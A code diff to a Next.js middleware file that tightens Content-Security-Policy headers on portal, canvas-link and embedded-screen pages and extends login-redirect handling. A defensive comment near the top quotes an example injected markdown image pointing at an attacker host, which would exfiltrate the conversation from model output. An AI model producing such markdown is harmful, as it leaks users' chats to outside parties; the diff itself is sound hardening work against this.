@@ -1,7 +1,8 @@
 import { NextResponse } from 'next/server';
 import type { NextRequest } from 'next/server';
 import { TokenManager } from '@/lib/license/token-manager';
-import { buildLoginPath, isChannelLinkPagePath, isPortalPagePath } from '@/lib/security/returnTo';
+import { EMBEDDED_SCREEN_CSP, isEmbeddedScreenPagePath } from '@/lib/security/embeddedScreenFrames';
+import { buildLoginPath, isCanvasLinkPagePath, isChannelLinkPagePath, isPortalPagePath } from '@/lib/security/returnTo';
 import {
   matchPortalHost,
   portalHostPagePath,
@@ -50,17 +51,22 @@ function applySecurityHeaders(response: NextResponse, pathname = ''): void {
   // Portal pages render model output as markdown, and markdown images load on
   // their own: an injected `![](https://attacker/?q=<conversation>)` would leak
   // the chat. Images may only come from this origin (or inline); this is the
-  // only directive, so nothing else on the page is affected.
-  if (isPortalPagePath(pathname)) {
+  // only directive, so nothing else on the page is affected. A canvas's neutral
+  // link shows the same model output (a canvas's markdown), so the same rule.
+  if (isPortalPagePath(pathname) || isCanvasLinkPagePath(pathname)) {
     response.headers.set('Content-Security-Policy', "img-src 'self' data: blob:");
+  }
+  // A page that runs someone else's screen in a frame: the frame may not navigate anywhere (see embeddedScreenFrames).
+  if (isEmbeddedScreenPagePath(pathname)) {
+    response.headers.set('Content-Security-Policy', EMBEDDED_SCREEN_CSP);
   }
 }
 
 /**
- * Where an unauthenticated visitor is sent. Portal pages (`/p/<key>`) and channel
- * link pages (`/channels/link/<token>`) are links people receive and open cold,
- * so they carry the way back through login. Every other path keeps the bare
- * `/login` it always had.
+ * Where an unauthenticated visitor is sent. Portal pages (`/p/<key>`), channel
+ * link pages (`/channels/link/<token>`) and canvas links (`/canvas/<id>`) are
+ * links people receive and open cold, so they carry the way back through login.
+ * Every other path keeps the bare `/login` it always had.
  *
  * `/p/*` is deliberately NOT a dashboard path: the project / no-project
  * redirect lives in the dashboard layout and nothing here ties it to
@@ -69,7 +75,7 @@ function applySecurityHeaders(response: NextResponse, pathname = ''): void {
  */
 function loginRedirectPath(request: NextRequest): string {
   const { pathname, search } = request.nextUrl;
-  return isPortalPagePath(pathname) || isChannelLinkPagePath(pathname)
+  return isPortalPagePath(pathname) || isChannelLinkPagePath(pathname) || isCanvasLinkPagePath(pathname)
     ? buildLoginPath(`${pathname}${search}`)
     : '/login';
 }
